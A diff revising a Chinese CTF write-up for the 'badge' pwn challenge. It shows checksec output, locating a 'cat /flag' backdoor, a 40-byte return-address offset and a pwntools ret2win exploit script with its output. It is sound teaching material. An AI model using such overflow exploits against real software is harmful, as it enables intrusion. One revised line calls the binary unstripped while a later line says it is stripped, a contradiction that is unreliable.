@@ -1,6 +1,6 @@
 # badge 题解
 
-这题不用自己拼 shellcode 或 ROP 链：程序里已经有一段能读出 flag 的代码，关键是找到它，再把返回地址改过去。
+程序运行起来只会打印访客证。我先搜了附件里的字符串，发现 `cat /flag` 也在二进制里；接下来要找的是哪段代码会执行它。
 
 拿到附件，`file` 和 `checksec` 走一遍：
 
@@ -17,7 +17,7 @@ $ checksec --file=badge
     PIE:        No PIE (0x400000)
 ```
 
-这里真正有用的是两点：输入能覆盖返回地址，而且目标函数地址固定。NX 不影响这条路，因为我们要跳到的是程序里已有的代码。
+附件没 strip、也没开 PIE，找到那段代码后地址可以直接用；栈上没有 canary，输入也能覆盖返回地址。
 
 正常玩一下：
 
@@ -33,20 +33,20 @@ $ checksec --file=badge
 打印完成。
 ```
 
-就是个打印访客证的小程序，输入什么打印什么，看着挺正常。
+输入 `Alice` 就原样打印，暂时看不出问题。
 
 ![checksec](images/01-checksec.png)
 
 *图 1：checksec，Partial RELRO、No PIE*
 
-真正露馅的是 `strings`：
+`strings` 能直接搜到命令字符串：
 
 ```
 $ strings -tx badge | grep 'cat /flag'
    2008 cat /flag
 ```
 
-`cat /flag` 直接写在字符串表里。附件 strip 过，函数名没了，但顺着 `0x2008` 找引用它的地方，会落到 `0x401176`。gdb 里看一眼：
+附件被 strip 过，函数名没了。我沿着字符串地址 `0x2008` 找引用，定位到 `0x401176`：
 
 ![backdoor](images/02-backdoor.png)
 
@@ -58,7 +58,7 @@ Ghidra 里那个函数就是一句 `system("cat /flag")`，后面跟一个 `exit
 
 *图 3：`FUN_00401176`*
 
-那就直接跳过去。`main` 里关键就这几行：
+目标函数地址是 `0x401176`。再看 `main` 读输入的地方：
 
 ```asm
 pwndbg> disassemble 0x4011da,0x401240
@@ -73,9 +73,9 @@ pwndbg> disassemble 0x4011da,0x401240
    0x0000000000401234:	call   0x401060 <read@plt>
 ```
 
-`buf` 在 `rbp-0x20`，`read` 却给了 `0x100` 字节；中间隔着 8 字节 saved rbp，所以返回地址在 `0x20 + 8 = 40`。
+`read` 往 `rbp-0x20` 写最多 `0x100` 字节。saved rbp 占 8 字节，从 `buf` 开始数 40 字节正好到返回地址。
 
-我不爱手算，直接 cyclic 对一下：
+用 cyclic 再确认一次：
 
 ```
 $ pwn cyclic -l 0x6161616c6161616b
@@ -86,7 +86,7 @@ $ pwn cyclic -l 0x6161616c6161616b
 
 *图 4：偏移 40*
 
-exp 就这么点东西：
+payload 是 40 字节填充，再接 backdoor 地址：
 
 ```python
 #!/usr/bin/env python3
@@ -106,7 +106,7 @@ p.sendline(b'A' * OFFSET + p64(BACKDOOR))
 print(p.recvall(timeout=3).decode(errors='replace'), end='')
 ```
 
-跑一下：
+运行后会看到：
 
 ```
 $ python3 solve.py
@@ -121,4 +121,4 @@ flag{local_test_flag}
 
 *图 5：拿到 flag*
 
-那行「警告」是程序自己发现名字太长打的，和利用没关系——跳到 backdoor 之后 `cat` 完就 `exit` 了。
+「姓名长度超出打印区域」是程序原本的提示。函数返回时已经跳到 `0x401176`，执行完 `cat /flag` 就退出了。
